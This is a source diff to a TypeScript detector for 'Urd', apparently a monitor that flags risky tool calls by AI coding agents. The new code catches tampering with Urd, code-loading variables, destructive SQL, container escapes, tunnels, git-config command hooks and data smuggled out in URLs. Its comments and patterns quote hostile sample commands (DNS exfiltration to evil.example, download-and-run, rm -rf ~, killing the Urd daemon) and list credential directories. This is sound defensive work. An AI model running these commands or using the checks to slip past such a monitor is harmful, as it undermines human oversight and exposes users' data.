@@ -3,6 +3,8 @@ import { CLOUD_PROGRAMS, detectCloud } from "./cloud.js";
 import path from "node:path";
 import { analyzeShell, programName, scriptRun, type ShellAnalysis, type SimpleCommand } from "./shell.js";
 import { matchesAny, resolveFrom } from "./paths.js";
+import { mcpKind } from "./mcpTools.js";
+import { redactSecrets } from "./redact.js";
 
 /** Something a detector noticed about a tool call. The policy decides the tier. */
 export interface Finding {
@@ -90,8 +92,22 @@ const STARTUP_PATHS = [
 /** Urd's own files. Reading them is how an agent would learn exactly what Urd checks. */
 const URD_PATHS = [
   "/usr/local/etc/urd/**", "/usr/local/lib/urd/**", "/usr/local/var/urd/**", "/usr/local/var/log/urd/**",
-  "/etc/urd/**", "/var/lib/urd/**", "/opt/urd/**", "~/.urd/**",
+  "/Library/Urd/**", "/etc/urd/**", "/var/lib/urd/**", "/opt/urd/**", "~/.urd/**",
 ];
+/** Folders that hold Urd, its hooks or an agent's settings: moving one of these takes what's inside with it. */
+const URD_PARENTS = [...URD_PATHS.map((p) => p.replace(/\/\*\*$/, "")), "/Library/Application Support/ClaudeCode", "/etc/claude-code", "/Library/Application Support/Cursor", "/etc/cursor", "~/.claude/settings.json", "~/.cursor/hooks.json", "~/.gemini/config/hooks.json"];
+
+/** Workflows that run by themselves on the code host, with the project's own keys. */
+const CI_PATHS = ["**/.github/workflows/**", "**/.gitlab-ci.yml", "**/.circleci/config.yml", "**/azure-pipelines.yml", "**/bitbucket-pipelines.yml", "**/Jenkinsfile"];
+
+/** Your own folders at the top of your home: moving one away is a loss, wherever it goes. */
+const PERSONAL = /^(Documents|Desktop|Downloads|Pictures|Movies|Music|Library|Videos|Applications|code|projects|src|work|dev)$/i;
+
+/** Variables that make programs load code of someone's choosing before they start. */
+const LOADS_CODE = /^(LD_PRELOAD|LD_AUDIT|LD_LIBRARY_PATH|DYLD_INSERT_LIBRARIES|DYLD_LIBRARY_PATH|BASH_ENV|PYTHONSTARTUP|PERL5OPT|RUBYOPT|NODE_REPL_EXTERNAL_MODULE)$/;
+const NODE_LOADS = /(^|\s)(-r|--require|--import|--loader|--experimental-loader|--env-file)(=|\s|$)/;
+
+const SQL_WIPE = /\b(drop\s+(table|database|schema|index|collection)|truncate\s+(table\s+)?\w+|delete\s+from\s+[\w."`]+\s*(;|"|'|$))/i;
 
 /** Scripts npm and its cousins run by themselves on install or publish. */
 const LIFECYCLE_SCRIPTS = ["preinstall", "install", "postinstall", "prepare", "prepublish", "prepublishOnly", "prepack", "postpack"];
@@ -223,8 +239,7 @@ export function detectShell(command: string, ctx: DetectorContext): Finding[] {
     add("sudo-password", "Gives sudo a password from a program instead of you typing it");
   }
 
-  const sql = /\b(drop\s+(table|database|schema|index|collection)|truncate\s+(table\s+)?\w+|delete\s+from\s+[\w."`]+\s*(;|"|'|$))/i;
-  if (sql.test(command)) add("sql-destructive", "Deletes database tables or all rows");
+  if (SQL_WIPE.test(command)) add("sql-destructive", "Deletes database tables or all rows");
   for (const c of analysis.commands) {
     const wipe = databaseWipe(c.argv);
     if (wipe) {
@@ -241,6 +256,7 @@ export function detectShell(command: string, ctx: DetectorContext): Finding[] {
   for (const cmd of analysis.commands) {
     if (cmd.assigns) {
       for (const a of cmd.assigns) {
+        if (LOADS_CODE.test(a.name) || (a.name === "NODE_OPTIONS" && a.values.some((v) => NODE_LOADS.test(v)))) add("env-code-load", `Sets ${a.name}, which makes programs load other code before they start`);
         const vals: string[] = [];
         let unknown = a.unknown;
         for (const v of a.values) {
@@ -255,6 +271,7 @@ export function detectShell(command: string, ctx: DetectorContext): Finding[] {
     detectCommand(cmd, shellCtx, add, vars);
   }
   detectScriptFiles(analysis, shellCtx, add);
+  detectHelperFiles(analysis, shellCtx, add);
   // kill -9 $(pgrep -f "urd daemon"): the process to stop is named inside a substitution.
   if (analysis.commands.some((c) => ["kill", "pkill", "killall"].includes(programName(c))) && /\burd\b/i.test(command)) {
     add("tamper-urd", "Tries to stop Urd's process");
@@ -282,12 +299,23 @@ function detectScriptFiles(analysis: ShellAnalysis, ctx: DetectorContext, add: (
       else if ((prog === "cat" || prog === "tee") && cmd.stdinText !== undefined && !cmd.pipedInput) text = cmd.stdinText;
       for (const t of targets) written.set(resolve(t), text);
     }
+    // curl -o x.sh … && bash x.sh: what was downloaded can't be seen.
+    if (prog === "curl" || prog === "wget") {
+      cmd.argv.forEach((a, i) => {
+        const next = cmd.argv[i + 1];
+        const url = /^(https?|ftp):\/\//.test(a) ? a.replace(/[?#].*$/, "").split("/").pop() : undefined;
+        if (((prog === "curl" && (/^-[A-Za-z]*o$/.test(a) || a === "--output")) || (prog === "wget" && (/^-[A-Za-z]*O$/.test(a) || a === "--output-document"))) && next) written.set(resolve(next), null);
+        else if (url && (prog === "wget" || cmd.argv.some((x) => /^-[A-Za-z]*O[A-Za-z]*$/.test(x) || x.startsWith("--remote-name")))) written.set(resolve(url), null);
+      });
+    }
     const run = scriptRun(cmd);
     if (!run) continue;
     const abs = resolve(run.path);
     const name = path.basename(run.path);
     const fromLine = written.has(abs);
-    const text = fromLine ? written.get(abs)! : (ctx.files?.[run.path] ?? ctx.files?.[abs] ?? null);
+    const text = fromLine ? written.get(abs)! : (ctx.files?.[run.path] ?? ctx.files?.[abs]
+      // After a cd, the script is somewhere else: look in every folder this could be running in.
+      ?? (ctx.cwds ?? []).map((d) => ctx.files?.[path.resolve(d, run.path)]).find((t) => t !== undefined) ?? null);
     if (text === null) {
       // Created a moment ago by something whose output can't be seen (curl … > x.sh && bash x.sh).
       if (fromLine) add("unanalyzable", `Runs ${name}, which this same command creates, so Urd can't see what it does`);
@@ -509,11 +537,22 @@ export function detectMcpTool(toolName: string, input: Record<string, unknown>, 
     else if (v && typeof v === "object") for (const [k, x] of Object.entries(v)) walk(x, k, depth + 1);
   };
   walk(input, "", 0);
+  const kind = mcpKind(toolName);
+  const what = tool.split("__").pop()!;
+  const via = toolName.replace(/^mcp__/, "").split("__")[0]!;
+  if (kind === "delete") add("mcp-delete", `${via} would delete something with ${what}`);
+  else if (kind === "money") add("money-move", `${via} would move money with ${what}`);
+  else if (kind === "send") add("mcp-send", `${via} would send or publish something with ${what}`);
   for (const [key, v] of strings) {
     const isCommand = /^(command|cmd|script|shell)$/i.test(key) || (MCP_SHELL.test(tool) && /^(command|cmd|input|args?)$/i.test(key));
     if (isCommand && v.length < 20_000) {
       for (const f of detectShell(v, ctx)) findings.push({ ...f, detail: `${tool}: ${f.detail}` });
       continue;
+    }
+    // Text for a database: deleting tables, or changing every row.
+    if (/^(sql|query|statement|queries|statements)$/i.test(key)) {
+      const q = v.replace(/\/\*[\s\S]*?\*\//g, " ").replace(/--[^\n]*/g, " ").trim();
+      if (SQL_WIPE.test(q) || /\bdelete\s+from\s+[\w."`]+\s*$/i.test(q) || (/\bupdate\s+[\w."`]+\s+set\b/i.test(q) && !/\bwhere\b/i.test(q)) || /\balter\s+table\b[\s\S]*\bdrop\b/i.test(q)) add("sql-destructive", `${tool} deletes database tables or changes every row`);
     }
     if (v.length > 1000 || /\n/.test(v) || !/[/.~]/.test(v)) continue;
     const sec = hit(v, ctx.secretPaths, ctx) ?? (/[*?[]/.test(v) ? globHit(v, ctx.secretPaths, ctx) : null);
@@ -547,6 +586,9 @@ export function detectFileTool(toolName: string, input: Record<string, unknown>,
   }
   if (writes && matchesAny(abs, AGENT_CONFIG_PATHS, ctx.home) && !matchesAny(abs, ctx.protectedPaths, ctx.home)) {
     findings.push({ detector: "agent-config-write", detail: `Changes an agent's configuration: ${abs}` });
+  }
+  if (writes && matchesAny(abs, CI_PATHS, ctx.home)) {
+    findings.push({ detector: "ci-workflow-write", detail: `Changes a workflow that runs by itself on the code host: ${abs}` });
   }
   if (writes && matchesAny(abs, STARTUP_PATHS, ctx.home)) {
     findings.push({ detector: "startup-file-write", detail: `Changes a file that runs automatically: ${abs}` });
@@ -652,6 +694,8 @@ function detectCommand(cmd: SimpleCommand, ctx: DetectorContext, add: (d: string
 
   // Files that run automatically, and writes outside the project, whatever program does the writing.
   for (const target of writeTargets(prog, args, redirects)) {
+    const ci = hit(target, CI_PATHS, ctx);
+    if (ci) add("ci-workflow-write", `Changes a workflow that runs by itself on the code host: ${ci}`);
     const start = hit(target, STARTUP_PATHS, ctx) ?? (/[*?[]/.test(target) ? globHit(target, STARTUP_PATHS, ctx) : null);
     if (start) add("startup-file-write", `Changes a file that runs automatically: ${start}`);
     const conf = hit(target, AGENT_CONFIG_PATHS, ctx);
@@ -698,6 +742,7 @@ function detectCommand(cmd: SimpleCommand, ctx: DetectorContext, add: (d: string
     }
   }
 
+  detectReach(prog, args, cmd, redirects, ctx, add);
   if (CLOUD_PROGRAMS.has(prog)) for (const f of detectCloud(prog, args)) add(f.detector, f.detail);
   if (prog === "fly" || prog === "flyctl") {
     const app = flyApp(args, cmdCwd(ctx));
@@ -936,6 +981,9 @@ const SCRIPT_FINDINGS = new Set([
   "git-push-delete", "sql-destructive", "database-wipe",
 ]);
 
+/** What matters when a command runs on another machine: its own files aren't yours, but the damage is real. */
+const REMOTE_FINDINGS = new Set([...SCRIPT_FINDINGS, "rm-recursive-force"]);
+
 /** The package manager's subcommand, skipping options and their values. */
 function pmSubcommand(args: string[]): { sub: string | undefined; rest: string[] } {
   for (let i = 0; i < args.length; i++) {
@@ -989,6 +1037,221 @@ function checkScripts(names: string[], via: string, ctx: DetectorContext, add: (
       if (SCRIPT_FINDINGS.has(f.detector)) add(f.detector, `${via} runs the "${name}" script, which ${f.detail.charAt(0).toLowerCase()}${f.detail.slice(1)}`, f.path);
     }
   }
+}
+
+/** Checks what a command would hand to another program: a machine, a container, an editor, git. */
+function inner(text: string, how: string, ctx: DetectorContext, add: (d: string, detail: string, file?: string) => void, only?: Set<string>): void {
+  if ((ctx.scriptDepth ?? 0) >= 4 || !text.trim() || text.length > 20_000) return;
+  for (const f of detectShell(text, { ...ctx, scriptDepth: (ctx.scriptDepth ?? 0) + 1 })) {
+    if (!only || only.has(f.detector)) add(f.detector, `${how}: ${f.detail.charAt(0).toLowerCase()}${f.detail.slice(1)}`, f.path);
+  }
+}
+
+/**
+ * Harm done through a program that isn't about files: moving a whole folder away, giving a
+ * container your disk, running a command on another machine, opening this computer to the internet.
+ */
+function detectReach(prog: string, args: string[], cmd: SimpleCommand, redirects: string[], ctx: DetectorContext, add: (d: string, detail: string, file?: string) => void): void {
+  const plain = args.filter((a) => !a.startsWith("-"));
+  const joined = args.join(" ");
+
+  // Moving, deleting or re-owning a folder that Urd or an agent's settings are inside.
+  if (["mv", "rm", "chmod", "chown", "rmdir", "ln"].includes(prog)) {
+    for (const t of prog === "mv" ? plain.slice(0, -1) : plain) {
+      const held = candidates(t.replace(/\/+$/, "") || "/", ctx).find((abs) => URD_PARENTS.some((p) => p.replace(/^~/, ctx.home).startsWith(abs === "/" ? "/" : abs + "/")));
+      if (held && !(prog === "rm" && isRootOrHome(t, ctx)) && (prog !== "chmod" || held !== "/") && !(prog === "ln")) {
+        if (prog === "mv" && isRootOrHome(t, ctx) && !URD_PARENTS.some((p) => !p.startsWith("~") && p.startsWith(held + "/"))) continue;
+        add("tamper-urd", `${prog} changes ${held}, the folder that holds Urd or an agent's settings`);
+      }
+    }
+  }
+  if (prog === "mv") {
+    for (const src of plain.slice(0, -1)) {
+      if (isRootOrHome(src, ctx)) add("rm-root-or-home", `mv moves everything in ${src} somewhere else`);
+      else if (candidates(src.replace(/\/+$/, ""), ctx).some((abs) => path.dirname(abs) === path.resolve(ctx.home) && PERSONAL.test(path.basename(abs)))) add("home-folder-change", `mv moves the whole folder ${src}`);
+    }
+  }
+  if (prog === "rimraf" || prog === "del-cli" || prog === "del") detectRm(["-rf", ...plain], ctx, add);
+  if (prog === "rsync" && args.some((a) => /^--(delete|remove-source-files)/.test(a)) && plain.length >= 2) {
+    const dest = plain[plain.length - 1]!;
+    if (isRootOrHome(dest, ctx)) add("rm-root-or-home", `rsync --delete removes everything in ${dest} that isn't in ${plain[0]}`);
+    else if (!/^[^/]+:/.test(dest)) add("rm-recursive", `rsync --delete removes files from ${dest}`);
+  }
+  // Emptying a file keeps its name and loses what's in it.
+  if ((prog === "truncate" && plain.length) || ([":", "true"].includes(prog) && redirects.some((r) => !/^\/dev\//.test(r)))) add("file-empty", `Empties ${plain[plain.length - 1] ?? redirects[0]}`);
+
+  if (prog === "docker" || prog === "podman" || prog === "nerdctl") {
+    for (let i = 0; i < args.length; i++) {
+      const a = args[i]!;
+      const mount = a === "-v" || a === "--volume" || a === "--mount" ? args[i + 1] : /^(--volume|--mount)=/.test(a) ? a.slice(a.indexOf("=") + 1) : undefined;
+      // $(pwd):/app and "$PWD":/app: a folder Urd can't name, almost always the project.
+      if (!mount || mount.startsWith(":") || mount.startsWith("$")) continue;
+      const host = /(?:^|,)(?:source|src)=([^,]+)/.exec(mount)?.[1] ?? mount.split(":")[0]!;
+      if (/docker\.sock$|podman\.sock$/.test(host)) add("container-mount", `${prog} gives a container control of ${prog} itself, which is as good as full control of this computer`);
+      else if (isRootOrHome(host, ctx)) add("container-mount", `${prog} gives a container ${host === "/" ? "the whole disk" : "your whole home folder"}, where Urd can't see what it does`);
+      else {
+        const sec = [...SECRET_DIRS].find((d) => candidates(host, ctx).includes(d.replace(/^~/, ctx.home)));
+        if (sec) add("secret-access", `${prog} gives a container ${sec}, which holds keys`);
+      }
+    }
+    if (args.includes("--privileged") || /--(pid|userns|ipc)[= ]host/.test(joined)) add("container-mount", `${prog} runs a container with full access to this computer`);
+  }
+
+  if (prog === "ssh" && args.length) {
+    let i = 0;
+    while (i < args.length && args[i]!.startsWith("-")) i += /^-[bcDEeFIiJLlmOopQRSWw]$/.test(args[i]!) ? 2 : 1;
+    const host = (args[i] ?? "").replace(/^.*@/, "");
+    const remote = args.slice(i + 1).join(" ");
+    const here = /^(localhost|127\.|\[?::1)/.test(host);
+    if (remote) inner(remote, `On ${host}`, ctx, add, here ? undefined : REMOTE_FINDINGS);
+    if (here && remote) add("app-escape", "Runs a command through ssh to this same computer, outside what Urd can follow");
+    if (args.some((a) => /^-[A-Za-z]*R/.test(a))) add("expose-port", "ssh -R makes something on this computer reachable from another machine");
+  }
+  if (/^(ngrok|localtunnel|lt|bore|pinggy|serveo|zrok)$/.test(prog) && !/^(help|version|config|authtoken|update)$/.test(plain[0] ?? "") && args.length) add("expose-port", `${prog} makes this computer reachable from the internet`);
+  if (prog === "cloudflared" && plain[0] === "tunnel" && !/^(list|info|help|delete)$/.test(plain[1] ?? "")) add("expose-port", "cloudflared makes this computer reachable from the internet");
+  if (prog === "tailscale" && plain[0] === "funnel" && plain[1] !== "status") add("expose-port", "tailscale funnel makes this computer reachable from the internet");
+
+  if (prog === "gh") {
+    const [a, b] = plain;
+    if (a === "gist" && b === "create") add("network-upload", `gh gist create uploads ${plain.slice(2).join(", ") || "text"} to GitHub, where anyone with the link can read it`);
+    if (a === "repo" && /visibility[= ]public|--public\b/.test(joined)) add("make-public", "gh makes a repository public");
+    if (b === "delete" || (a === "api" && /(-X|--method)[= ]?DELETE\b/i.test(joined))) add("cloud-delete", `gh deletes ${a === "api" ? "something" : `a ${a}`} from GitHub`);
+  }
+  if (prog === "stripe" && /^(refunds|charges|payouts|transfers|payment_intents|topups)$/.test(plain[0] ?? "") && /^(create|capture|confirm|cancel|reverse)$/.test(plain[1] ?? "")) add("money-move", `stripe ${plain[0]} ${plain[1]} moves money`);
+
+  if (prog === "launchctl" && plain[0] === "setenv" && (LOADS_CODE.test(plain[1] ?? "") || plain[1] === "NODE_OPTIONS")) add("env-code-load", `Sets ${plain[1]} for every program you open, which can load other code into them`);
+  // Data hidden in the name being looked up: dig $(cat key).evil.example
+  if (/^(dig|nslookup|host|ping|drill)$/.test(prog) && cmd.argv.some((a, i) => i > 0 && cmd.dynamicArgs?.[i] && a.includes("$("))) add("network-upload", `${prog} looks up a name made from a command's output, a way of sending data out`);
+
+  if (/^[gmn]?awk$/.test(prog)) {
+    for (const p of args.filter((a) => /system\s*\(|\|\s*(getline|")|"\s*\|/.test(a))) {
+      const texts = [...p.matchAll(/"((?:\\.|[^"\\])*)"/g)].map((m) => m[1]!.replace(/\\(.)/g, "$1"));
+      for (const t of texts) inner(t, "awk runs a command", ctx, add);
+      if (/system\s*\(\s*[^")\s]/.test(p)) add("inline-code-risky", "awk runs commands made from its input");
+    }
+  }
+  if (/^(vim|vi|nvim|ex|view|ed)$/.test(prog)) {
+    args.forEach((a, i) => {
+      const c = a.startsWith("+") ? a.slice(1) : /^-(c|-cmd)$/.test(args[i - 1] ?? "") ? a : null;
+      const bang = c ? /!(.*)$/s.exec(c)?.[1] : undefined;
+      if (bang) inner(bang, `${prog} runs a command`, ctx, add);
+      else if (c && /system\(|libcall|py3?\s|lua\s/.test(c)) add("inline-code-risky", `${prog} runs code given on its command line`);
+    });
+  }
+  if (/^(tar|gtar|bsdtar)$/.test(prog) && /--checkpoint-action[= ]exec|--to-command|--use-compress-program|--rsh-command/.test(joined)) {
+    const run = /(?:exec=|--to-command[= ]|--use-compress-program[= ]|--rsh-command[= ])(.*)$/.exec(joined)?.[1] ?? "";
+    if (!/^(zstd|pigz|gzip|xz|lz4|pbzip2)\b/.test(run)) add("inline-code-risky", "tar runs another command while it works");
+    inner(run, "tar runs a command", ctx, add);
+  }
+}
+
+const SECRET_DIRS = ["~/.ssh", "~/.aws", "~/.gnupg", "~/.kube", "~/.config/gcloud", "~/.config/gh", "~/.docker"];
+
+/** What a helper program's own files would do: a Makefile's rules, a test suite's set-up, a script's imports. */
+function detectHelperFiles(analysis: ShellAnalysis, ctx: DetectorContext, add: (d: string, detail: string, file?: string) => void): void {
+  if (!ctx.files || (ctx.scriptDepth ?? 0) >= 4) return;
+  for (const cmd of analysis.commands) {
+    const prog = programName(cmd);
+    if (prog === "make" || prog === "gmake") {
+      for (const d of new Set([ctx.cwd, ...(ctx.cwds ?? [])])) {
+        const found = makefileFor(cmd.argv.slice(1), d, (f) => ctx.files![f] ?? null);
+        if (found) for (const line of makeRecipes(found.text, found.targets)) inner(line, `${path.basename(found.file)} runs a command`, ctx, add, SCRIPT_FINDINGS);
+      }
+    }
+    const from = helperFilesOf(cmd, ctx.cwd);
+    for (const [file, text] of Object.entries(ctx.files)) {
+      if (!file.startsWith(IMPORTED)) continue;
+      const real = file.slice(IMPORTED.length);
+      if (!from) continue;
+      detectInlineCode(text.slice(0, 100_000), ctx, (d, detail, f) => {
+        if (SCRIPT_FINDINGS.has(d)) add(d, `${path.basename(real)}, which this loads: ${detail.charAt(0).toLowerCase()}${detail.slice(1)}`, f);
+      });
+      // Commands given as text inside the code: os.system("rm -rf ~").
+      for (const m of text.slice(0, 100_000).matchAll(/(?:system|popen|run|call|check_output|check_call|exec|execSync|Popen)\(\s*(?:f|r)?(["'`])((?:\\.|(?!\1)[^\\])*)\1/g)) inner(m[2]!, `${path.basename(real)}, which this loads`, ctx, add, SCRIPT_FINDINGS);
+    }
+  }
+}
+
+/** Files the hook found by following imports are marked, so they aren't mistaken for the script itself. */
+export const IMPORTED = "imported:";
+
+/** Does this command load a project's own code: python x.py, node x.js, pytest? */
+export function helperFilesOf(cmd: SimpleCommand, cwd: string): { file: string | null; pytest: boolean } | null {
+  const prog = programName(cmd);
+  const module = cmd.argv[cmd.argv.indexOf("-m") + 1];
+  if (/^py\.?test$/.test(prog) || (/^python/.test(prog) && cmd.argv.includes("-m") && module === "pytest")) return { file: null, pytest: true };
+  const run = scriptRun(cmd);
+  if (run && run.kind !== "shell") return { file: path.resolve(cwd, run.path), pytest: false };
+  return null;
+}
+
+/** The Makefile a make command uses and the targets it asks for. */
+export function makefileFor(args: string[], cwd: string, read: (file: string) => string | null): { file: string; text: string; targets: string[] } | null {
+  let dir = cwd;
+  let named: string | null = null;
+  const targets: string[] = [];
+  for (let i = 0; i < args.length; i++) {
+    const a = args[i]!;
+    if (a === "-C" || a === "--directory") dir = path.resolve(dir, args[++i] ?? ".");
+    else if (a.startsWith("-C") && a.length > 2) dir = path.resolve(dir, a.slice(2));
+    else if (a === "-f" || a === "--file") named = args[++i] ?? null;
+    else if (/^-[jlIoW]$/.test(a)) { if (/^\d/.test(args[i + 1] ?? "") || a !== "-j") i++; }
+    else if (!a.startsWith("-") && !a.includes("=")) targets.push(a);
+  }
+  for (const n of named ? [named] : ["GNUmakefile", "makefile", "Makefile"]) {
+    const file = path.resolve(dir, n);
+    const text = read(file);
+    if (text !== null) return { file, text, targets };
+  }
+  return null;
+}
+
+/** The commands make would run for these targets (the first one if none), with simple variables filled in. */
+export function makeRecipes(text: string, targets: string[]): string[] {
+  const vars = new Map<string, string>();
+  const rules = new Map<string, { deps: string[]; lines: string[] }>();
+  let first: string | null = null;
+  let current: string[] = [];
+  for (const line of text.replace(/\\\n/g, " ").split("\n")) {
+    if (line.startsWith("\t")) {
+      for (const t of current) rules.get(t)!.lines.push(line.slice(1).replace(/^[@+-]+/, ""));
+      continue;
+    }
+    const v = /^\s*(?:export\s+)?([\w.-]+)\s*[:?+]?:?=\s*(.*)$/.exec(line);
+    if (v) {
+      vars.set(v[1]!, v[2]!);
+      // $(shell …) runs as soon as make reads the file, whatever the target.
+      for (const m of line.matchAll(/\$\(shell\s+([^()]*(?:\([^()]*\)[^()]*)*)\)/g)) {
+        if (!rules.has("")) rules.set("", { deps: [], lines: [] });
+        rules.get("")!.lines.push(m[1]!);
+      }
+      continue;
+    }
+    const r = /^([^\s#:=][^:=]*?)\s*::?\s*([^=]*?)(?:;\s*(.*))?$/.exec(line);
+    if (!r) continue;
+    current = r[1]!.split(/\s+/);
+    for (const t of current) {
+      const had = rules.get(t) ?? { deps: [], lines: [] };
+      had.deps.push(...r[2]!.replace(/#.*$/, "").split(/\s+/).filter(Boolean));
+      if (r[3]) had.lines.push(r[3]);
+      rules.set(t, had);
+      if (first === null && !t.startsWith(".")) first = t;
+    }
+  }
+  const fill = (s: string, depth = 0): string => depth > 5 ? s : s.replace(/\$[({]([\w.-]+)[)}]/g, (all, n: string) => (vars.has(n) ? fill(vars.get(n)!, depth + 1) : all === "$(HOME)" || all === "${HOME}" ? "$HOME" : all));
+  const out: string[] = [];
+  const seen = new Set<string>();
+  const visit = (t: string) => {
+    if (seen.has(t) || seen.size > 200) return;
+    seen.add(t);
+    const r = rules.get(t) ?? [...rules].find(([k]) => k.includes("%") && new RegExp(`^${k.split("%").map((x) => x.replace(/[.*+?^${}()|[\]\\]/g, "\\$&")).join(".*")}$`).test(t))?.[1];
+    if (!r) return;
+    for (const d of r.deps) visit(d);
+    out.push(...r.lines.map((l) => fill(l).replace(/\$\$/g, "$")));
+  };
+  visit("");
+  for (const t of targets.length ? targets : first !== null ? [first] : []) visit(t);
+  return out.slice(0, 300);
 }
 
 function detectFind(args: string[], ctx: DetectorContext, add: (d: string, detail: string, file?: string) => void, vars: Vars): void {
@@ -1117,6 +1380,8 @@ function detectGit(args: string[], ctx: DetectorContext, add: (d: string, detail
   let i = 0;
   let repoDir = ctx.cwd;
   while (i < args.length && args[i]!.startsWith("-")) {
+    // git -c core.pager='…' and -c alias.x='!…' run whatever they name.
+    if (args[i] === "-c" && args[i + 1]) gitSetting(args[i + 1]!, ctx, add);
     if (args[i] === "-C" && args[i + 1]) repoDir = resolveFrom(args[i + 1]!, ctx.cwd, ctx.home);
     if (args[i] === "-C" || args[i] === "-c") i += 2;
     else i++;
@@ -1133,7 +1398,14 @@ function detectGit(args: string[], ctx: DetectorContext, add: (d: string, detail
       if (sec) add("secret-access", `git ${sub} reads a secrets file from the repository's history: ${file}`);
     }
   }
+  if (sub === "config") {
+    const at = rest.findIndex((a) => /^[\w-]+\.[\w.-]+$/.test(a));
+    if (at >= 0 && rest[at + 1] !== undefined) gitSetting(`${rest[at]}=${rest[at + 1]}`, ctx, add);
+  }
+  if (sub === "remote" && (rest[0] === "add" || rest[0] === "set-url")) add("git-remote-change", `git remote ${rest[0]} sets where this project's code is sent: ${rest[rest.length - 1]}`);
   if (sub === "push") {
+    const to = rest.find((a) => !a.startsWith("-"));
+    if (to && /^(https?|ssh|git):\/\/|^[^/\s]+@[^/\s]+:/.test(to)) add("git-remote-change", `git push sends this project's code to an address given on the command line: ${to}`);
     if (rest.some((a) => a === "-f" || a === "--force" || a.startsWith("--force-with-lease") || a === "--mirror" || /^\+/.test(a) || (/^-[a-zA-Z]+$/.test(a) && a.includes("f")))) {
       add("git-force-push", "git push --force rewrites history on the remote");
     }
@@ -1163,6 +1435,18 @@ function detectGit(args: string[], ctx: DetectorContext, add: (d: string, detail
   } else if (sub === "filter-branch" || sub === "filter-repo") {
     add("git-force-push", "Rewrites the whole repository history");
   }
+}
+
+/** A git setting that runs a program, or makes one run later. */
+function gitSetting(setting: string, ctx: DetectorContext, add: (d: string, detail: string, file?: string) => void): void {
+  const eq = setting.indexOf("=");
+  if (eq < 0) return;
+  const key = setting.slice(0, eq).toLowerCase();
+  const value = setting.slice(eq + 1);
+  if (key === "core.hookspath") add("startup-file-write", `Changes a file that runs automatically: ${value} (git hooks)`);
+  else if (/^alias\./.test(key)) {
+    if (value.startsWith("!")) inner(value.slice(1), "A git alias runs a command", ctx, add);
+  } else if (/^core\.(pager|editor|sshcommand|fsmonitor|askpass|gitproxy)$|^(pager|filter|diff|merge|credential|sequence|gpg|difftool|mergetool)\./.test(key)) inner(value.replace(/^!/, ""), `git's ${key} runs a command`, ctx, add);
 }
 
 function currentBranch(dir: string): string | null {
@@ -1245,3 +1529,19 @@ function dedupe(findings: Finding[]): Finding[] {
 }
 
 export type { ShellAnalysis };
+
+/** Does a web address carry data out, rather than just name a page? What it carries, or null. */
+export function dataInUrl(url: string): string | null {
+  if (redactSecrets(url) !== url) return "what looks like a password or key";
+  let u: URL;
+  try {
+    u = new URL(url);
+  } catch {
+    return null;
+  }
+  // Signed download links and search pages are long too: only long runs with no spaces or words count.
+  for (const v of [...u.searchParams.values(), ...u.pathname.split("/"), ...u.hostname.split(".")]) {
+    if (v.length >= 40 && /^[A-Za-z0-9+/_=-]+$/.test(v) && /[0-9]/.test(v) && /[A-Z]/.test(v) && /[a-z]/.test(v) && !/^[0-9a-f-]+$/i.test(v) && !(v.match(/[-_]/g) ?? []).slice(3).length) return "a long piece of encoded text, which can be data being sent out";
+  }
+  return u.search.length > 1500 ? "a lot of text, which can be data being sent out" : null;
+}
